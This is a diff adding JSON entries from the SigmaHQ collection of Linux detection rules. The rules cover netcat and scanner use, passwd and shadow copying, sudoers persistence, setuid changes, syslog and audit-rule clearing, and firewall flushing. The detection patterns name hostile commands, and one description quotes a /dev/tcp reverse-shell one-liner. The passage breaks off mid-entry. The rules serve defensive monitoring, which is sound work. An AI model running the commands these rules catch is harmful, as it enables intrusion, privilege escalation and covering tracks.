+  "falsepositives": [
+   "Legitimate administration activities"
+  ],
+  "detection_yaml": "selection_netcat: \u23ce   Image|endswith: \u23ce   - /nc \u23ce   - /ncat \u23ce   - /netcat \u23ce   - /socat \u23ce selection_network_scanning_tools: \u23ce   Image|endswith: \u23ce   - /autorecon \u23ce   - /hping \u23ce   - /hping2 \u23ce   - /hping3 \u23ce   - /naabu \u23ce   - /nmap \u23ce   - /nping \u23ce   - /telnet \u23ce   - /zenmap \u23ce filter_main_netcat_listen_flag: \u23ce   CommandLine|contains: \u23ce   - ' --listen ' \u23ce   - ' -l ' \u23ce condition: (selection_netcat and not filter_main_netcat_listen_flag) or selection_network_scanning_tools",
+  "github_path": "process_creation/proc_creation_lnx_susp_network_utilities_execution.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_susp_network_utilities_execution.yml"
+ },
+ {
+  "id": "13f08f54-e705-4498-91fd-cce9d9cee9f1",
+  "title": "Potentially Suspicious Shell Script Creation in Profile Folder",
+  "status": "test",
+  "description": "Detects the creation of shell scripts under the \"profile.d\" path.",
+  "author": "Joseliyo Sanchez, @Joseliyo_Jstnk",
+  "date": "2023-06-02",
+  "modified": "2023-06-02",
+  "level": "low",
+  "logsource_category": "file_event",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "file_event",
+  "technique_ids": [],
+  "falsepositives": [
+   "Legitimate shell scripts in the \"profile.d\" directory could be common in your environment. Apply additional filter accordingly via \"image\", by adding specific filenames you \"trust\" or by correlating it with other events.",
+   "Regular file creation during system update or software installation by the package manager"
+  ],
+  "detection_yaml": "selection: \u23ce   TargetFilename|contains: /etc/profile.d/ \u23ce   TargetFilename|endswith: \u23ce   - .csh \u23ce   - .sh \u23ce condition: selection",
+  "github_path": "file_event/file_event_lnx_susp_shell_script_under_profile_directory.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/file_event/file_event_lnx_susp_shell_script_under_profile_directory.yml"
+ },
+ {
+  "id": "fa4aaed5-4fe0-498d-bbc0-08e3346387ba",
+  "title": "Copy Passwd Or Shadow From TMP Path",
+  "status": "test",
+  "description": "Detects when the file \"passwd\" or \"shadow\" is copied from tmp path",
+  "author": "Joseliyo Sanchez, @Joseliyo_Jstnk",
+  "date": "2023-01-31",
+  "modified": "2023-01-31",
+  "level": "high",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1552.001"
+  ],
+  "falsepositives": [
+   "Unknown"
+  ],
+  "detection_yaml": "selection_img: \u23ce   Image|endswith: /cp \u23ce selection_path: \u23ce   CommandLine|contains: /tmp/ \u23ce selection_file: \u23ce   CommandLine|contains: \u23ce   - passwd \u23ce   - shadow \u23ce condition: all of selection_*",
+  "github_path": "process_creation/proc_creation_lnx_cp_passwd_or_shadow_tmp.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_cp_passwd_or_shadow_tmp.yml"
+ },
+ {
+  "id": "c67fc22a-0be5-4b4f-aad5-2b32c4b69523",
+  "title": "Symlink Etc Passwd",
+  "status": "test",
+  "description": "Detects suspicious command lines that look as if they would create symbolic links to /etc/passwd",
+  "author": "Florian Roth (Nextron Systems)",
+  "date": "2019-04-05",
+  "modified": "2021-11-27",
+  "level": "high",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "builtin",
+  "technique_ids": [
+   "T1204.001"
+  ],
+  "falsepositives": [
+   "Unknown"
+  ],
+  "detection_yaml": "keywords: \u23ce - ln -s -f /etc/passwd \u23ce - ln -s /etc/passwd \u23ce condition: keywords",
+  "github_path": "builtin/lnx_symlink_etc_passwd.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/builtin/lnx_symlink_etc_passwd.yml"
+ },
+ {
+  "id": "0ac15ec3-d24f-4246-aa2a-3077bb1cf90e",
+  "title": "Privileged User Has Been Created",
+  "status": "test",
+  "description": "Detects the addition of a new user to a privileged group such as \"root\" or \"sudo\"",
+  "author": "Pawel Mazur",
+  "date": "2022-12-21",
+  "modified": "2025-01-21",
+  "level": "high",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "builtin",
+  "technique_ids": [
+   "T1098",
+   "T1136.001"
+  ],
+  "falsepositives": [
+   "Administrative activity"
+  ],
+  "detection_yaml": "selection_new_user: \u23ce - new user \u23ce selection_uids_gids: \u23ce - GID=0, \u23ce - UID=0, \u23ce - GID=10, \u23ce - GID=27, \u23ce condition: all of selection_*",
+  "github_path": "builtin/lnx_privileged_user_creation.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/builtin/lnx_privileged_user_creation.yml"
+ },
+ {
+  "id": "b28e4eb3-8bbc-4f0c-819f-edfe8e2f25db",
+  "title": "ESXi Account Creation Via ESXCLI",
+  "status": "test",
+  "description": "Detects user account creation on ESXi system via esxcli",
+  "author": "Cedric Maurugeon",
+  "date": "2023-08-22",
+  "modified": "2023-08-22",
+  "level": "medium",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1059.012",
+   "T1136"
+  ],
+  "falsepositives": [
+   "Legitimate administration activities"
+  ],
+  "detection_yaml": "selection: \u23ce   Image|endswith: /esxcli \u23ce   CommandLine|contains|all: \u23ce   - 'system ' \u23ce   - 'account ' \u23ce   - 'add ' \u23ce condition: selection",
+  "github_path": "process_creation/proc_creation_lnx_esxcli_user_account_creation.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_esxcli_user_account_creation.yml"
+ },
+ {
+  "id": "ddb26b76-4447-4807-871f-1b035b2bfa5d",
+  "title": "Persistence Via Sudoers.d Files",
+  "status": "test",
+  "description": "Detects the creation or modification of files within the \"sudoers.d\" directory on Linux systems.\nSuch activity may indicate an attempt to establish or maintain privilege escalation by granting specific users elevated permissions.\nUnauthorized changes to sudoers files are a common technique used by attackers to persist administrative access.",
+  "author": "Nasreddine Bencherchali (Nextron Systems)",
+  "date": "2022-07-05",
+  "modified": "2026-03-18",
+  "level": "medium",
+  "logsource_category": "file_event",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "file_event",
+  "technique_ids": [
+   "T1548.003"
+  ],
+  "falsepositives": [
+   "Creation of legitimate files in sudoers.d folder as part of administrator work"
+  ],
+  "detection_yaml": "selection: \u23ce   TargetFilename|startswith: /etc/sudoers.d/ \u23ce filter_main_dpkg: \u23ce   Image|endswith: /usr/bin/dpkg \u23ce   TargetFilename: /etc/sudoers.d/README.dpkg-new \u23ce condition: selection and not 1 of filter_main_*",
+  "github_path": "file_event/file_event_lnx_persistence_sudoers_files.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/file_event/file_event_lnx_persistence_sudoers_files.yml"
+ },
+ {
+  "id": "49aae26c-450e-448b-911d-b3c13d178dfc",
+  "title": "Linux Keylogging with Pam.d",
+  "status": "test",
+  "description": "Detect attempt to enable auditing of TTY input",
+  "author": "Pawel Mazur",
+  "date": "2021-05-24",
+  "modified": "2022-12-18",
+  "level": "high",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "auditd",
+  "subfolder": "auditd",
+  "technique_ids": [
+   "T1003",
+   "T1056.001"
+  ],
+  "falsepositives": [
+   "Administrative work"
+  ],
+  "detection_yaml": "selection_path_events: \u23ce   type: PATH \u23ce   name: \u23ce   - /etc/pam.d/system-auth \u23ce   - /etc/pam.d/password-auth \u23ce selection_tty_events: \u23ce   type: \u23ce   - TTY \u23ce   - USER_TTY \u23ce condition: 1 of selection_*",
+  "github_path": "auditd/lnx_auditd_keylogging_with_pam_d.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/auditd/lnx_auditd_keylogging_with_pam_d.yml"
+ },
+ {
+  "id": "00eee2a5-fdb0-4746-a21d-e43fbdea5681",
+  "title": "Linux Doas Conf File Creation",
+  "status": "stable",
+  "description": "Detects the creation of doas.conf file in linux host platform.",
+  "author": "Sittikorn S, Teoderick Contreras",
+  "date": "2022-01-20",
+  "modified": "2022-12-31",
+  "level": "medium",
+  "logsource_category": "file_event",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "file_event",
+  "technique_ids": [
+   "T1548"
+  ],
+  "falsepositives": [
+   "Unlikely"
+  ],
+  "detection_yaml": "selection: \u23ce   TargetFilename|endswith: /etc/doas.conf \u23ce condition: selection",
+  "github_path": "file_event/file_event_lnx_doas_conf_creation.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/file_event/file_event_lnx_doas_conf_creation.yml"
+ },
+ {
+  "id": "067d8238-7127-451c-a9ec-fa78045b618b",
+  "title": "Linux Doas Tool Execution",
+  "status": "stable",
+  "description": "Detects the doas tool execution in linux host platform. This utility tool allow standard users to perform tasks as root, the same way sudo does.",
+  "author": "Sittikorn S, Teoderick Contreras",
+  "date": "2022-01-20",
+  "modified": "2022-01-20",
+  "level": "low",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1548"
+  ],
+  "falsepositives": [
+   "Unlikely"
+  ],
+  "detection_yaml": "selection: \u23ce   Image|endswith: /doas \u23ce condition: selection",
+  "github_path": "process_creation/proc_creation_lnx_doas_execution.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_doas_execution.yml"
+ },
+ {
+  "id": "ed447910-bc30-4575-a598-3a2e49516a7a",
+  "title": "Linux Setuid Capability Set on a Binary via Setcap Utility",
+  "status": "experimental",
+  "description": "Detects the use of the 'setcap' utility to set the 'setuid' capability (cap_setuid) on a binary file.\nThis capability allows a non privileged process to make arbitrary manipulations of user IDs (UIDs), including setting its current UID to a value that would otherwise be restricted (i.e. UID 0, the root user).\nThis behavior can be used by adversaries to backdoor a binary in order to escalate privileges again in the future if needed.",
+  "author": "Luc G\u00e9naux",
+  "date": "2026-01-24",
+  "modified": "2026-01-24",
+  "level": "low",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1548",
+   "T1554"
+  ],
+  "falsepositives": [
+   "Unknown"
+  ],
+  "detection_yaml": "selection: \u23ce   Image|endswith: /setcap \u23ce   CommandLine|contains: cap_setuid \u23ce condition: selection",
+  "github_path": "process_creation/proc_creation_lnx_cap_setuid.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_cap_setuid.yml"
+ },
+ {
+  "id": "c21c4eaa-ba2e-419a-92b2-8371703cbe21",
+  "title": "Setuid and Setgid",
+  "status": "test",
+  "description": "Detects suspicious change of file privileges with chown and chmod commands",
+  "author": "\u00d6mer G\u00fcnal",
+  "date": "2020-06-16",
+  "modified": "2022-10-05",
+  "level": "low",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1548.001"
+  ],
+  "falsepositives": [
+   "Legitimate administration activities"
+  ],
+  "detection_yaml": "selection_root: \u23ce   CommandLine|contains: chown root \u23ce selection_perm: \u23ce   CommandLine|contains: \u23ce   - ' chmod u+s' \u23ce   - ' chmod g+s' \u23ce condition: all of selection_*",
+  "github_path": "process_creation/proc_creation_lnx_setgid_setuid.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_setgid_setuid.yml"
+ },
+ {
+  "id": "e76b413a-83d0-4b94-8e4c-85db4a5b8bdc",
+  "title": "Suspicious OpenSSH Daemon Error",
+  "status": "test",
+  "description": "Detects suspicious SSH / SSHD error messages that indicate a fatal or suspicious error that could be caused by exploiting attempts",
+  "author": "Florian Roth (Nextron Systems)",
+  "date": "2017-06-30",
+  "modified": "2021-11-27",
+  "level": "medium",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "sshd",
+  "subfolder": "builtin",
+  "technique_ids": [
+   "T1190"
+  ],
+  "falsepositives": [
+   "Unknown"
+  ],
+  "detection_yaml": "keywords: \u23ce - unexpected internal error \u23ce - unknown or unsupported key type \u23ce - invalid certificate signing key \u23ce - invalid elliptic curve value \u23ce - incorrect signature \u23ce - error in libcrypto \u23ce - unexpected bytes remain after decoding \u23ce - 'fatal: buffer_get_string: bad string' \u23ce - 'Local: crc32 compensation attack' \u23ce - bad client public DH value \u23ce - Corrupted MAC on input \u23ce condition: keywords",
+  "github_path": "builtin/sshd/lnx_sshd_susp_ssh.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/builtin/sshd/lnx_sshd_susp_ssh.yml"
+ },
+ {
+  "id": "3fcc9b35-39e4-44c0-a2ad-9e82b6902b31",
+  "title": "Syslog Clearing or Removal Via System Utilities",
+  "status": "test",
+  "description": "Detects specific commands commonly used to remove or empty the syslog. Which is a technique often used by attacker as a method to hide their tracks",
+  "author": "Max Altgelt (Nextron Systems), Roberto Rodriguez (Cyb3rWard0g), OTR (Open Threat Research), MSTIC",
+  "date": "2021-10-15",
+  "modified": "2025-10-15",
+  "level": "high",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1685.006"
+  ],
+  "falsepositives": [
+   "Log rotation.",
+   "Maintenance."
+  ],
+  "detection_yaml": "selection_file: \u23ce   CommandLine|contains: /var/log/syslog \u23ce selection_command_rm: \u23ce   Image|endswith: /rm \u23ce   CommandLine|contains: \u23ce   - ' -r ' \u23ce   - ' -f ' \u23ce   - ' -rf ' \u23ce   - /var/log/syslog \u23ce selection_command_unlink: \u23ce   Image|endswith: /unlink \u23ce selection_command_mv: \u23ce   Image|endswith: /mv \u23ce selection_command_truncate: \u23ce   Image|endswith: /truncate \u23ce   CommandLine|contains|all: \u23ce   - '0 ' \u23ce   - /var/log/syslog \u23ce   CommandLine|contains: \u23ce   - '-s ' \u23ce   - '-c ' \u23ce   - --size \u23ce selection_command_ln: \u23ce   Image|endswith: /ln \u23ce   CommandLine|contains|all: \u23ce   - '/dev/null ' \u23ce   - /var/log/syslog \u23ce   CommandLine|contains: \u23ce   - '-sf ' \u23ce   - '-sfn ' \u23ce   - '-sfT ' \u23ce selection_command_cp: \u23ce   Image|endswith: /cp \u23ce   CommandLine|contains: /dev/null \u23ce selection_command_shred: \u23ce   Image|endswith: /shred \u23ce   CommandLine|contains: '-u ' \u23ce selection_unique_other: \u23ce   CommandLine|contains: \u23ce   - ' > /var/log/syslog' \u23ce   - ' >/var/log/syslog' \u23ce   - ' >| /var/log/syslog' \u23ce   - ': > /var/log/syslog' \u23ce   - :> /var/log/syslog \u23ce   - :>/var/log/syslog \u23ce   - '>|/var/log/syslog' \u23ce selection_unique_journalctl: \u23ce   CommandLine|contains: \u23ce   - journalctl --vacuum \u23ce   - journalctl --rotate \u23ce condition: (selection_file and 1 of selection_command_*) or 1 of selection_unique_*",
+  "github_path": "process_creation/proc_creation_lnx_clear_syslog.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_clear_syslog.yml"
+ },
+ {
+  "id": "38eb1dbb-011f-40b1-a126-cf03a0210563",
+  "title": "ESXi Syslog Configuration Change Via ESXCLI",
+  "status": "test",
+  "description": "Detects changes to the ESXi syslog configuration via \"esxcli\"",
+  "author": "Cedric Maurugeon",
+  "date": "2023-09-04",
+  "modified": "2023-09-04",
+  "level": "medium",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1059.012",
+   "T1685",
+   "T1690"
+  ],
+  "falsepositives": [
+   "Legitimate administrative activities"
+  ],
+  "detection_yaml": "selection: \u23ce   Image|endswith: /esxcli \u23ce   CommandLine|contains|all: \u23ce   - system \u23ce   - syslog \u23ce   - config \u23ce   CommandLine|contains: ' set' \u23ce condition: selection",
+  "github_path": "process_creation/proc_creation_lnx_esxcli_syslog_config_change.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_esxcli_syslog_config_change.yml"
+ },
+ {
+  "id": "a5b977d6-8a81-4475-91b9-49dbfcd941f7",
+  "title": "Remove Immutable File Attribute - Auditd",
+  "status": "test",
+  "description": "Detects removing immutable file attribute.",
+  "author": "Jakob Weinzettl, oscd.community",
+  "date": "2019-09-23",
+  "modified": "2022-11-26",
+  "level": "medium",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "auditd",
+  "subfolder": "auditd",
+  "technique_ids": [
+   "T1222.002"
+  ],
+  "falsepositives": [
+   "Administrator interacting with immutable files (e.g. for instance backups)."
+  ],
+  "detection_yaml": "selection: \u23ce   type: EXECVE \u23ce   a0|contains: chattr \u23ce   a1|contains: -i \u23ce condition: selection",
+  "github_path": "auditd/execve/lnx_auditd_chattr_immutable_removal.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/auditd/execve/lnx_auditd_chattr_immutable_removal.yml"
+ },
+ {
+  "id": "f34047d9-20d3-4e8b-8672-0a35cc50dc71",
+  "title": "System Information Discovery - Auditd",
+  "status": "test",
+  "description": "Detects System Information Discovery commands",
+  "author": "Pawel Mazur",
+  "date": "2021-09-03",
+  "modified": "2023-03-06",
+  "level": "low",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "auditd",
+  "subfolder": "auditd",
+  "technique_ids": [
+   "T1082"
+  ],
+  "falsepositives": [
+   "Likely"
+  ],
+  "detection_yaml": "selection_1: \u23ce   type: PATH \u23ce   name: \u23ce   - /etc/lsb-release \u23ce   - /etc/redhat-release \u23ce   - /etc/issue \u23ce selection_2: \u23ce   type: EXECVE \u23ce   a0: \u23ce   - uname \u23ce   - uptime \u23ce   - lsmod \u23ce   - hostname \u23ce   - env \u23ce selection_3: \u23ce   type: EXECVE \u23ce   a0: grep \u23ce   a1|contains: \u23ce   - vbox \u23ce   - vm \u23ce   - xen \u23ce   - virtio \u23ce   - hv \u23ce selection_4: \u23ce   type: EXECVE \u23ce   a0: kmod \u23ce   a1: list \u23ce condition: 1 of selection_*",
+  "github_path": "auditd/lnx_auditd_system_info_discovery.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/auditd/lnx_auditd_system_info_discovery.yml"
+ },
+ {
+  "id": "3761e026-f259-44e6-8826-719ed8079408",
+  "title": "Linux Network Service Scanning - Auditd",
+  "status": "test",
+  "description": "Detects enumeration of local or remote network services.",
+  "author": "Alejandro Ortuno, oscd.community",
+  "date": "2020-10-21",
+  "modified": "2023-09-26",
+  "level": "low",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "auditd",
+  "subfolder": "auditd",
+  "technique_ids": [
+   "T1046"
+  ],
+  "falsepositives": [
+   "Legitimate administration activities"
+  ],
+  "detection_yaml": "selection: \u23ce   type: SYSCALL \u23ce   exe|endswith: \u23ce   - /telnet \u23ce   - /nmap \u23ce   - /netcat \u23ce   - /nc \u23ce   - /ncat \u23ce   - /nc.openbsd \u23ce   key: network_connect_4 \u23ce condition: selection",
+  "github_path": "auditd/syscall/lnx_auditd_network_service_scanning.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/auditd/syscall/lnx_auditd_network_service_scanning.yml"
+ },
+ {
+  "id": "214e7e6c-f21b-47ff-bb6f-551b2d143fcf",
+  "title": "Clipboard Collection with Xclip Tool - Auditd",
+  "status": "test",
+  "description": "Detects attempts to collect data stored in the clipboard from users with the usage of xclip tool.\nXclip has to be installed.\nHighly recommended using rule on servers, due to high usage of clipboard utilities on user workstations.",
+  "author": "Pawel Mazur",
+  "date": "2021-09-24",
+  "modified": "2022-11-26",
+  "level": "low",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "auditd",
+  "subfolder": "auditd",
+  "technique_ids": [
+   "T1115"
+  ],
+  "falsepositives": [
+   "Legitimate usage of xclip tools"
+  ],
+  "detection_yaml": "selection: \u23ce   type: EXECVE \u23ce   a0: xclip \u23ce   a1: \u23ce   - -selection \u23ce   - -sel \u23ce   a2: \u23ce   - clipboard \u23ce   - clip \u23ce   a3: -o \u23ce condition: selection",
+  "github_path": "auditd/execve/lnx_auditd_clipboard_collection.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/auditd/execve/lnx_auditd_clipboard_collection.yml"
+ },
+ {
+  "id": "bed26dea-4525-47f4-b24a-76e30e44ffb0",
+  "title": "Audit Rules Deleted Via Auditctl",
+  "status": "experimental",
+  "description": "Detects the execution of 'auditctl' with the '-D' command line parameter, which deletes all configured audit rules and watches on Linux systems.\nThis technique is commonly used by attackers to disable audit logging and cover their tracks by removing monitoring capabilities.\nRemoval of audit rules can significantly impair detection of malicious activities on the affected system.",
+  "author": "Mohamed LAKRI",
+  "date": "2025-10-17",
+  "modified": "2025-10-17",
+  "level": "high",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1685.004"
+  ],
+  "falsepositives": [
+   "An administrator troubleshooting. Investigate all attempts."
+  ],
+  "detection_yaml": "selection: \u23ce   Image|endswith: /auditctl \u23ce   CommandLine|re: -D \u23ce condition: selection",
+  "github_path": "process_creation/proc_creation_lnx_auditctl_clear_rules.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_auditctl_clear_rules.yml"
+ },
+ {
+  "id": "bb382fd5-b454-47ea-a264-1828e4c766d6",
+  "title": "Shell Invocation via Apt - Linux",
+  "status": "test",
+  "description": "Detects the use of the \"apt\" and \"apt-get\" commands to execute a shell or proxy commands.\nSuch behavior may be associated with privilege escalation, unauthorized command execution, or to break out from restricted environments.",
+  "author": "Nasreddine Bencherchali (Nextron Systems)",
+  "date": "2022-12-28",
+  "modified": "2024-09-02",
+  "level": "medium",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1083"
+  ],
+  "falsepositives": [
+   "Unknown"
+  ],
+  "detection_yaml": "selection: \u23ce   Image|endswith: \u23ce   - /apt \u23ce   - /apt-get \u23ce   CommandLine|contains: APT::Update::Pre-Invoke::= \u23ce condition: selection",
+  "github_path": "process_creation/proc_creation_lnx_apt_shell_execution.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_apt_shell_execution.yml"
+ },
+ {
+  "id": "700fb7e8-2981-401c-8430-be58e189e741",
+  "title": "Suspicious Package Installed - Linux",
+  "status": "test",
+  "description": "Detects installation of suspicious packages using system installation utilities",
+  "author": "Nasreddine Bencherchali (Nextron Systems)",
+  "date": "2023-01-03",
+  "modified": "2026-01-01",
+  "level": "medium",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1553.004"
+  ],
+  "falsepositives": [
+   "Legitimate administration activities"
+  ],
+  "detection_yaml": "selection_tool_apt: \u23ce   Image|endswith: \u23ce   - /apt \u23ce   - /apt-get \u23ce   CommandLine|contains: install \u23ce selection_tool_yum: \u23ce   Image|endswith: /yum \u23ce   CommandLine|contains: \u23ce   - localinstall \u23ce   - install \u23ce selection_tool_rpm: \u23ce   Image|endswith: /rpm \u23ce   CommandLine|contains: -i \u23ce selection_tool_dpkg: \u23ce   Image|endswith: /dpkg \u23ce   CommandLine|contains: \u23ce   - --install \u23ce   - -i \u23ce selection_keyword: \u23ce   CommandLine|contains: \u23ce   - nmap \u23ce   - ' nc' \u23ce   - netcat \u23ce   - wireshark \u23ce   - tshark \u23ce   - openconnect \u23ce   - proxychains \u23ce   - socat \u23ce condition: 1 of selection_tool_* and selection_keyword",
+  "github_path": "process_creation/proc_creation_lnx_install_suspicious_packages.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_install_suspicious_packages.yml"
+ },
+ {
+  "id": "95d61234-7f56-465c-6f2d-b562c6fedbc4",
+  "title": "Linux Package Uninstall",
+  "status": "test",
+  "description": "Detects linux package removal using builtin tools such as \"yum\", \"apt\", \"apt-get\" or \"dpkg\".",
+  "author": "Tuan Le (NCSGroup), Nasreddine Bencherchali (Nextron Systems)",
+  "date": "2023-03-09",
+  "modified": "2023-03-09",
+  "level": "low",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1070"
+  ],
+  "falsepositives": [
+   "Administrator or administrator scripts might delete packages for several reasons (debugging, troubleshooting)."
+  ],
+  "detection_yaml": "selection_yum: \u23ce   Image|endswith: /yum \u23ce   CommandLine|contains: \u23ce   - erase \u23ce   - remove \u23ce selection_apt: \u23ce   Image|endswith: \u23ce   - /apt \u23ce   - /apt-get \u23ce   CommandLine|contains: \u23ce   - remove \u23ce   - purge \u23ce selection_dpkg: \u23ce   Image|endswith: /dpkg \u23ce   CommandLine|contains: \u23ce   - '--remove ' \u23ce   - ' -r ' \u23ce selection_rpm: \u23ce   Image|endswith: /rpm \u23ce   CommandLine|contains: ' -e ' \u23ce condition: 1 of selection_*",
+  "github_path": "process_creation/proc_creation_lnx_remove_package.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_remove_package.yml"
+ },
+ {
+  "id": "53059bc0-1472-438b-956a-7508a94a91f0",
+  "title": "Disable System Firewall",
+  "status": "test",
+  "description": "Detects disabling of system firewalls which could be used by adversaries to bypass controls that limit usage of the network.",
+  "author": "Pawel Mazur",
+  "date": "2022-01-22",
+  "modified": "2022-01-22",
+  "level": "high",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "auditd",
+  "subfolder": "auditd",
+  "technique_ids": [
+   "T1686"
+  ],
+  "falsepositives": [
+   "Admin activity"
+  ],
+  "detection_yaml": "selection: \u23ce   type: SERVICE_STOP \u23ce   unit: \u23ce   - firewalld \u23ce   - iptables \u23ce   - ufw \u23ce condition: selection",
+  "github_path": "auditd/service_stop/lnx_auditd_disable_system_firewall.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/auditd/service_stop/lnx_auditd_disable_system_firewall.yml"
+ },
+ {
+  "id": "3be619f4-d9ec-4ea8-a173-18fdd01996ab",
+  "title": "Flush Iptables Ufw Chain",
+  "status": "test",
+  "description": "Detect use of iptables to flush all firewall rules, tables and chains and allow all network traffic",
+  "author": "Joseliyo Sanchez, @Joseliyo_Jstnk",
+  "date": "2023-01-18",
+  "modified": "2023-01-18",
+  "level": "medium",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1686"
+  ],
+  "falsepositives": [
+   "Network administrators"
+  ],
+  "detection_yaml": "selection_img: \u23ce   Image|endswith: \u23ce   - /iptables \u23ce   - /xtables-legacy-multi \u23ce   - /iptables-legacy-multi \u23ce   - /ip6tables \u23ce   - /ip6tables-legacy-multi \u23ce selection_params: \u23ce   CommandLine|contains: \u23ce   - -F \u23ce   - -Z \u23ce   - -X \u23ce selection_ufw: \u23ce   CommandLine|contains: \u23ce   - ufw-logging-deny \u23ce   - ufw-logging-allow \u23ce   - ufw6-logging-deny \u23ce   - ufw6-logging-allow \u23ce condition: all of selection_*",
+  "github_path": "process_creation/proc_creation_lnx_iptables_flush_ufw.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_iptables_flush_ufw.yml"
+ },
+ {
+  "id": "323ff3f5-0013-4847-bbd4-250b5edb62cc",
+  "title": "Modify System Firewall",
+  "status": "test",
+  "description": "Detects the removal of system firewall rules. Adversaries may only delete or modify a specific system firewall rule to bypass controls limiting network usage or access.\nDetection rules that match only on the disabling of firewalls will miss this.",
+  "author": "IAI",
+  "date": "2023-03-06",
+  "modified": "2025-10-12",
+  "level": "medium",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "auditd",
+  "subfolder": "auditd",
+  "technique_ids": [
+   "T1686"
+  ],
+  "falsepositives": [
+   "Legitimate admin activity"
+  ],
+  "detection_yaml": "selection1: \u23ce   type: EXECVE \u23ce   a0: iptables \u23ce   a1|contains: DROP \u23ce selection2: \u23ce   type: EXECVE \u23ce   a0: firewall-cmd \u23ce   a1|contains: remove \u23ce selection3: \u23ce   type: EXECVE \u23ce   a0: ufw \u23ce   a1|contains: delete \u23ce selection4: \u23ce   type: EXECVE \u23ce   a0: nft \u23ce   a1|contains: \u23ce   - delete \u23ce   - flush \u23ce condition: 1 of selection*",
+  "github_path": "auditd/execve/lnx_auditd_modify_system_firewall.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/auditd/execve/lnx_auditd_modify_system_firewall.yml"
+ },
+ {
+  "id": "83dcd9f6-9ca8-4af7-a16e-a1c7a6b51871",
+  "title": "Linux Reverse Shell Indicator",
+  "status": "test",
+  "description": "Detects a bash contecting to a remote IP address (often found when actors do something like 'bash -i >& /dev/tcp/10.0.0.1/4242 0>&1')",
+  "author": "Florian Roth (Nextron Systems)",
+  "date": "2021-10-16",
+  "modified": "2022-12-25",
+  "level": "critical",
